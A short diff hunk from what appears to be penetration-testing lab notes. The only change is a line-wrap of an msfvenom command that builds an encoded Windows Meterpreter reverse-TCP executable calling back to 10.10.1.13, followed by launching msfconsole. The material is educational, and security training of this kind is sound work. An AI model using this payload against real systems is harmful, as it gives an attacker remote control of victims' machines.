@@ -114,8 +114,8 @@ run vnc
 
 ```bash
 # Create a malicious Windows executable file.
-msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -e x86/shikata_ga_nai -b "\x00" LHOST=10.10.1.13 -f exe \
-  > /home/attacker/Desktop/Exploit.exe
+msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -e x86/shikata_ga_nai -b "\x00" \
+  LHOST=10.10.1.13 -f exe > /home/attacker/Desktop/Exploit.exe
 
 # Run Metasploit
 msfconsole
